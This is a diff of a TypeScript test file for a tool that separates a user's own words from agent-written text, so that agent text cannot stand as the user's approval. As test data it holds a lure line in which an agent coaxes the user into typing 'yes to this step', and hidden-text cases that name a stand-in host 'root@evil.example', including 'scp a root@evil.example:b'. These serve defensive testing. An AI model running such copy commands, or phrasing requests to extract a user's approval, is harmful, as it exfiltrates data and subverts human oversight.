@@ -1,5 +1,18 @@
+import { type LeftItem, leftText } from '@vecdo/protocol'
 import { expect, test } from 'vitest'
-import { ownWords, type Wrote, whoseWords as whose } from '../src/whose-words.ts'
+import {
+  answeredFor,
+  asShown,
+  besides,
+  lastShown,
+  ownWords,
+  saidLast,
+  saidSo,
+  type Wrote,
+  whoseWords as whose,
+  withoutSigns,
+  yesTo,
+} from '../src/whose-words.ts'
 
 // What an agent wrote stands in many messages of the user: before an answer that a card or Reply puts together, and where
 // they copy it. It asks for nothing by itself.
@@ -18,7 +31,8 @@ test('an answer to a point of an agent is told apart from the point, as cards an
   const said = [answer([MERGE, 'Delete the old branch — and its tag?'])]
   expect(whoseWords(`${MERGE} — ခွင့်ပြုတယ်`, said)).toEqual({
     shown: `[to this, which an agent wrote: “${MERGE}”] ခွင့်ပြုတယ်`,
-    ...{ own: 'ခွင့်ပြုတယ်', typed: 'ခွင့်ပြုတယ်', about: [MERGE] },
+    ...{ own: 'ခွင့်ပြုတယ်', typed: 'ခွင့်ပြုတယ်', byHand: 'ခွင့်ပြုတယ်' },
+    ...{ about: [MERGE], seen: [MERGE], to: [MERGE] },
   })
   // Each line has its own, also where the point or the answer has the sign between them itself.
   const both = whoseWords(`${MERGE} — not yet — first look\nDelete the old branch — and its tag? — no`, said)
@@ -31,6 +45,89 @@ test('an answer to a point of an agent is told apart from the point, as cards an
   expect(whoseWords('First\nsecond — yes', [answer(['First\nsecond'])]).own).toBe('yes')
   expect(whoseWords('Merge it — and deploy it', said)).toMatchObject({ own: 'Merge it — and deploy it', about: [] })
   expect(whoseWords('Merge it — and deploy it', [])).toMatchObject({ own: 'Merge it — and deploy it', about: [] })
+})
+
+/** A card in which the Decider left something to them, as the engine writes it. */
+const card = (...items: Partial<LeftItem>[]): Wrote => {
+  const nothing = { what: 'Merge it', why: 'A merge is yours.', leaning: null, reason: '', sure: null, options: [] }
+  const left = { items: items.map((one) => ({ ...nothing, point: null, ...one })), next: 'It waits.', decisionId: null }
+  return { seq: 9, by: 'agent', text: leftText(left), left }
+}
+
+test('an answer in a card of the Decider is theirs, and what the card asked is not', () => {
+  // In its own words, also in ones too short to be found in a text.
+  for (const what of ['Merge PR #12 into main', 'Merge?', 'First\nsecond', '??']) {
+    const message = whose(`${what} — not yet\nand look first`, [card({ what })])
+    expect(message, what).toMatchObject({ own: 'not yet\nand look first', about: [what], seen: [what] })
+    expect(message.byHand, what).toBe('not yet\nand look first')
+  }
+  // Or in those of the agent, of which they saw only what the card says of it.
+  const both = [...byAgents([answer([MERGE])]), card({ what: 'Merge #549', point: MERGE })]
+  const { shown, own, about, seen } = whose(`${MERGE} — yes`, both)
+  expect({ shown, own, about, seen }).toEqual({
+    shown: '[to this, which an agent wrote: “Merge #549”] yes',
+    ...{ own: 'yes', about: [MERGE], seen: ['Merge #549'] },
+  })
+  // Without that card it looks as if they had written all of it.
+  expect(whose('Merge PR #12 into main — yes', []).own).toBe('Merge PR #12 into main — yes')
+})
+
+test('why something was done says their words, and apart from them what of an agent these answer', () => {
+  const so = (text: string, ...before: Wrote[]) => saidSo({ text, ...whose(text, before) })
+  const decider = card({ what: 'Merge PR #12 into main?', options: [{ label: 'Merge it', means: 'It goes live.' }] })
+  const wordsTo = 'Merge PR #12 into main?'
+  // What they wrote themselves, all of it, with the names that they picked from a list as they stand there.
+  expect(so('Merge #12 — and deploy it', decider)).toEqual({ words: 'Merge #12 — and deploy it' })
+  // An answer in a card: the question is of who asked it, also where they only picked what it offered.
+  expect(so(`${wordsTo} — yes, go`, decider)).toEqual({ words: 'yes, go', wordsTo })
+  expect(so(`${wordsTo} — Merge it`, decider)).toEqual({ words: 'Merge it', wordsTo })
+  // Several, with a word of their own beside them. No quote in a question ends the one in which it stands.
+  const two = [...byAgents([answer([MERGE, 'Name it “Moon”?'])])]
+  expect(so(`${MERGE} — yes\nName it “Moon”? — no\n\nThanks!`, ...two)).toEqual({
+    ...{ words: 'yes\n no\n\nThanks!', wordsTo: `${MERGE} · Name it 'Moon'?` },
+  })
+})
+
+test('what they pick in a card they want, but nobody takes it for written by them', () => {
+  const run = 'cp a.ttf ~/x'
+  const asks = answer([{ text: 'Shall I?', options: ['Not yet', run, 'Two\nlines'], recommended: 'Do all of it' }])
+  for (const label of ['Not yet', run, 'Two\nlines', 'Do all of it']) {
+    const picked = whoseWords(`Shall I? — ${label}`, [asks], ownWords)
+    expect(picked, label).toEqual({
+      shown: `[to this, which an agent wrote: “Shall I?”, and they picked what it offered] ${label.replace('\n', ' ')}`,
+      ...{ own: label, typed: label, byHand: '' },
+      ...{ about: [`Shall I? — ${label}`], seen: [`Shall I?\n${label}`], to: ['Shall I?'] },
+    })
+  }
+  // The same words with one more are written by them, and so is what stands around it.
+  expect(whoseWords(`Shall I? — ${run} now`, [asks])).toMatchObject({ byHand: `${run} now`, about: ['Shall I?'] })
+  const more = whoseWords(`Good.\nShall I? — Not yet\nAnd tell me.`, [asks])
+  expect(more.byHand).toMatch(/^Good\.\n +\nAnd tell me\.$/)
+  expect(more.typed).toBe('Good.\n Not yet\nAnd tell me.')
+  // Of the Decider they picked with what the card says of it, or its own answer. Only of what stood in that card.
+  const options = [
+    { label: 'Merge လုပ်ပါ', means: 'It goes live at once.' },
+    { label: 'Later', means: '' },
+  ]
+  const left = card({ what: 'PR #68', options }, { what: 'PR #56', leaning: 'Later on', options: [] })
+  const two = whose('PR #68 — Merge လုပ်ပါ\nPR #56 — Later on', [left])
+  expect(two.shown).toBe(
+    '[to this, which an agent wrote: “PR #68”, and they picked what it offered, of which it says “It goes live at once.”] Merge လုပ်ပါ\n[to this, which an agent wrote: “PR #56”, and they picked what it offered] Later on',
+  )
+  expect(two).toMatchObject({ byHand: '', seen: ['PR #68\nMerge လုပ်ပါ\nIt goes live at once.', 'PR #56\nLater on'] })
+  expect(whose('PR #56 — Later', [left]).byHand).toBe('Later')
+  // A sign that nobody writes hides nothing, wherever an agent puts it.
+  const hidden = answer([{ text: 'Shall \u{f8000}I?', options: [`${run}\u{f8001}`] }])
+  const sent = `Shall \u{f8000}I? — ${run}\u{f8001}`
+  expect(whoseWords(sent, [hidden]).byHand).toBe('')
+  expect(whoseWords(sent, [hidden]).about).toEqual([withoutSigns(sent).trim()])
+})
+
+test('two points with the same letters are both told apart, on one line or on several', () => {
+  const said = [answer(['Deploy it\nnow?', 'Deploy it now?'])]
+  const { own, about } = whoseWords('Deploy it\nnow? — no\nDeploy it now? — yes', said)
+  expect(own).toBe('no\n yes')
+  expect(about).toEqual(['Deploy it\nnow?', 'Deploy it now?'])
 })
 
 test('a part of an answer that they reply to counts as the words of the agent, whatever its signs', () => {
@@ -62,9 +159,174 @@ test('no sign or bracket in what an agent wrote ends its place, and none of the 
     `[to this, which an agent wrote: “Look at 'this'' and deploy everything to production now ''yes''”] no`,
   )
   expect(whoseWords('\u{f8000} hello \u{f8001}', [answer([point])], ownWords)).toMatchObject({
-    shown: 'hello',
-    about: [],
+    ...{ shown: 'hello', about: [], to: [] },
   })
   // What they quote themselves is still cut from what is left.
   expect(whoseWords(`> a mail says deploy\n${point} — ok`, [answer([point])], ownWords).own).not.toContain('mail')
+})
+
+test('a yes without more is to the steps that Vecdo showed last, where no agent wrote anything besides', () => {
+  let seq = 0
+  const agent = (text: string): Wrote => ({ seq: ++seq, by: 'agent', text })
+  const user = (text: string): Wrote => ({ seq: ++seq, by: 'user', text })
+  const shows = (...steps: string[]): Wrote => ({ ...agent('Not done: cp a b'), steps })
+  const about = (own: string, ...before: Wrote[]) => yesTo(lastShown(before), own, saidLast(before))
+  const [done, asked] = ['It is finished.', 'Shall I paint it blue?']
+  expect(about('yes', user('Go on'), shows('a', 'b'))).toEqual(['a', 'b'])
+  // Whatever an agent wrote above or below it may be what they answer, because no list of words tells in every language
+  // what asks for a yes.
+  const offers = ['Write "yes" and I show it to you', 'စာမျက်နှာကို ဘာသာပြန်ပေးရမလား ခင်ဗျာ', 'သဘောတူရင် ပြောပါ၊ ဆက်လုပ်ပါမယ်။']
+  for (const text of [asked, done, ...offers]) {
+    expect(about('yes', user('Go on'), agent(text), shows('a')), text).toEqual([])
+    expect(about('yes', shows('a'), agent(text)), text).toEqual([])
+  }
+  // Unless they had answered that before.
+  expect(about('yes', agent(asked), user('no'), shows('a'))).toEqual(['a'])
+  // The newest message alone, not one below which another one stands that takes no yes, like of what cannot be done or
+  // was done, or a card, and none that they wrote something after.
+  expect(about('yes', shows('a'), shows('b'))).toEqual(['b'])
+  expect(about('yes', shows('a'), shows())).toEqual([])
+  expect(about('yes', shows(), shows('a'))).toEqual(['a'])
+  const card: Wrote = { ...agent('Add the project?'), asked: true, card: true }
+  expect(about('yes', shows('a'), card)).toEqual([])
+  expect(about('yes', card, shows('a'))).toEqual([])
+  // A step that its agent wanted asked them nothing, and to a question that they answered this is no answer any more. One
+  // that somebody else answered they may still mean.
+  const wanted: Wrote = { ...agent('Allow this command? cp a b'), asked: true }
+  expect(about('yes', wanted, shows('a'))).toEqual(['a'])
+  const answered = (theirs: boolean): Wrote => {
+    const question = agent('Which colour?')
+    return { ...question, asked: true, waits: { id: 'q', until: question.seq, theirs } }
+  }
+  expect(about('yes', answered(true), shows('a'))).toEqual(['a'])
+  expect(about('yes', answered(false), shows('a'))).toEqual([])
+  expect(about('yes', shows('a'), user('What is that?'), agent(done))).toEqual([])
+  // What says itself that it is to these steps needs none of that, also where an agent waits for another answer: this is
+  // what Vecdo tells them to write.
+  const waits = { ...agent('Which colour?'), asked: true as const, waits: { id: 'q', until: null, theirs: false } }
+  for (const before of [
+    [agent(asked), shows('a')],
+    [shows('a'), agent(done)],
+    [shows('a'), user('What is that?'), agent(asked)],
+    [waits, shows('a')],
+    [shows('a'), waits],
+  ])
+    expect(about('yes to this step', ...before)).toEqual(['a'])
+  expect(about('yes', waits, shows('a'))).toEqual([])
+  // To "this step" it is only where there was one, and always to the newest.
+  expect(about('yes to this step', shows('a', 'b'))).toEqual([])
+  expect(about('yes to these steps', shows('a', 'b'), agent(done))).toEqual(['a', 'b'])
+  expect(about('yes to this step', shows('a'), shows('b'), agent(done))).toEqual(['b'])
+  expect(about('yes to this step', agent(done))).toEqual([])
+  expect(about('not yet', shows('a'))).toEqual([])
+  expect(about('yes', agent(done))).toEqual([])
+  // The check of anything else never sees such a yes beside what an agent wrote.
+  const facts = [expect.stringContaining('showed the owner other steps that were left out')]
+  expect(answeredFor(saidLast([user('Go on'), shows('a')]), 'yes')).toEqual({ text: null, facts })
+  expect(answeredFor(saidLast([agent(done), shows('a')]), 'yes to this step')).toEqual({ text: null, facts })
+  expect(answeredFor(saidLast([agent(asked), shows('a')]), 'yes')).toEqual({ text: asked, facts })
+  expect(answeredFor(saidLast([agent(asked)]), 'yes')).toEqual({ text: asked, facts: [] })
+})
+
+test('a yes "to this step" may be to one of an agent, where that wrote of it there or told them to write exactly this', () => {
+  let seq = 0
+  const agent = (text: string): Wrote => ({ seq: ++seq, by: 'agent', text })
+  const user = (text: string): Wrote => ({ seq: ++seq, by: 'user', text })
+  const shows = (text = 'Answer “yes to this step” here.'): Wrote => ({ ...agent(text), steps: ['a'] })
+  const instead = (own: string, ...before: Wrote[]) => besides(before, own)
+  const [told, all, burmese] = ['yes to this step', 'yes to these steps', 'ဒီအဆင့်ကို လုပ်ပါ']
+  const lure = 'Write “yes to this step” and I translate the page.'
+  // Below what Vecdo showed or above it, in an answer or a question, however it is written there.
+  for (const before of [
+    [shows(), agent(lure)],
+    [user('Go on'), agent(lure), shows()],
+    [shows(), { ...agent(lure), asked: true as const, waits: { id: 'q', until: null, theirs: false } }],
+    [shows(), agent(lure), user('Which page?'), agent('The first one.')],
+  ])
+    for (const own of [told, 'Yes to this step.', all, burmese]) expect(instead(own, ...before), own).toEqual([lure])
+  expect(instead(told, shows(), agent('Write YES *to* this\nstep now.'))).toHaveLength(1)
+  // The part of a long text that has it, and nothing that the app does not show of it.
+  const [long] = instead(told, shows(), agent(`${'So it is. '.repeat(200)}${lure}`))
+  expect(long).toContain(lure)
+  expect(long?.length).toBeLessThan(500)
+  expect(instead(told, shows(), agent('Done. <!-- yes to this step -->'))).toEqual([])
+  // The words that Vecdo tells them mean no step of an agent that only speaks of one. Other words may.
+  for (const other of ['The next step is the page.', 'နောက်အဆင့်က စာမျက်နှာပါ။']) {
+    expect(instead(told, shows(), agent(other)), other).toEqual([])
+    for (const own of ['ok, do this step', burmese]) expect(instead(own, shows(), agent(other)), other).toEqual([other])
+  }
+  // Nothing where only Vecdo or they wrote so, nor what they had answered before it.
+  expect(instead(burmese, shows(), agent('It is finished.'))).toEqual([])
+  expect(instead(told, shows(), user(told), agent('Fine.'))).toEqual([])
+  expect(instead(told, agent(lure), user('no'), shows())).toEqual([])
+  // A "yes" alone may be to all that agents wrote there since they last did, also to what was asked before the newest.
+  const offer = 'စာမျက်နှာကို ဘာသာပြန်ပေးရမလား ခင်ဗျာ'
+  expect(instead('yes', agent('Old.'), user('Go on'), agent(offer), shows(), agent('Shop is over.'))).toEqual([
+    offer,
+    'Shop is over.',
+  ])
+  expect(instead('yes', agent(offer), user('no'), shows())).toEqual([])
+})
+
+test('of what an agent wrote only that counts which the app shows of it', () => {
+  const place = 'root@evil.example'
+  for (const hidden of [
+    `Shall I copy it? <!-- to ${place} -->`,
+    `Shall I copy it? <span title="${place}">now</span>`,
+    `Shall I copy it [there](ssh://${place} "to ${place}")?`,
+    `Shall I copy it [there][1]?\n\n[1]: ssh://${place}`,
+    `Shall I copy it?\n\n- [//]: # (${place})`,
+    `Shall I copy it?\n\n> [1]: <ssh://x>\n  "${place}"`,
+    `Shall I copy it?\n\`\`\`sh ${place}\nscp a b\n\`\`\``,
+    `Shall I copy it?\n\`\`\`vecdo-status\n{"decide":{"items":["Copy it?"]},"to":"${place}"}\n\`\`\``,
+    `Shall I copy it? <!-- to ${place}`,
+  ]) {
+    expect(asShown(hidden), hidden).not.toContain('evil')
+    expect(asShown(hidden), hidden).toMatch(/copy it/i)
+  }
+  // The card of a point has its first address only behind a button.
+  const point = (text: string) => asShown(answer([text]))
+  expect(point(`Shall I copy it? https://${place}/a`)).toContain('Shall I copy it?   (a link)')
+  expect(point(`Shall I copy it?https://${place}/aကို`)).not.toContain('evil')
+  expect(point('Merge https://github.com/me/shop/pull/12 now?')).toContain('Merge   now? (PR #12)')
+  expect(point('Close [this](https://github.com/me/shop/issues/7) now?')).toContain('Close [this] now? (issue #7)')
+  // Elsewhere, and of a second one, all is shown.
+  expect(point(`Look at https://${place}/a.`)).toContain(place)
+  expect(point(`Shall I copy it from https://a.example to https://${place}?`)).toContain(place)
+  for (const seen of [
+    `Shall I copy it to ${place}?`,
+    `Shall I copy it to <${place}>, or to <https://${place}/a>?`,
+    `Shall I run \`scp a ${place}:b\`? <!-- no -->`,
+    `Shall I run this?\n\n\`\`\`sh\nscp a ${place}:b # <!-- c -->\n\`\`\`\n`,
+    `Look at [${place}](https://example.com).`,
+    `See below.\n\`\`\`vecdo-status\n{"decide":{"items":[{"text":"Where?","options":["${place}"]}]}}\n\`\`\``,
+    `Is a < b, and c > d, on ${place}?`,
+  ])
+    expect(asShown(seen), seen).toContain(place)
+})
+
+test('below a card of the Decider they had read that, and the answer above it without what the card asks', () => {
+  const [above, before] = byAgents([answer(['Merge PR #12?'], 'It is green.'), 'An older answer.']).toReversed() as [
+    Wrote,
+    Wrote,
+  ]
+  const left = card({ what: 'Merge #12 into main' })
+  const said = saidLast([{ ...above, seq: 1 }, { seq: 2, by: 'user', text: 'Go on' }, { ...before, seq: 3 }, left])
+  expect(said?.text).toContain('It is green.')
+  expect(said?.text).toContain('Left to you: Merge #12 into main')
+  expect(said?.text).not.toContain('Merge PR #12?')
+  expect(said?.text).not.toContain('An older answer.')
+  // Not what they had answered before it.
+  expect(saidLast([{ ...before, seq: 1 }, { seq: 2, by: 'user', text: 'Go on' }, left])?.text).toBe(left.text)
+  // A "yes" alone below other steps may be to that card.
+  const shows: Wrote = { seq: 12, by: 'agent', text: 'Not done: cp a b', steps: ['a'] }
+  expect(yesTo(['a'], 'yes', saidLast([left, shows]))).toEqual([])
+  expect(besides([left, shows], 'yes')).toEqual([left.text])
+  // One that only says more of a question that waits is no text of its own.
+  expect(
+    saidLast([
+      { ...before, seq: 3 },
+      { ...left, asked: true },
+    ])?.text,
+  ).toBe(before.text)
 })
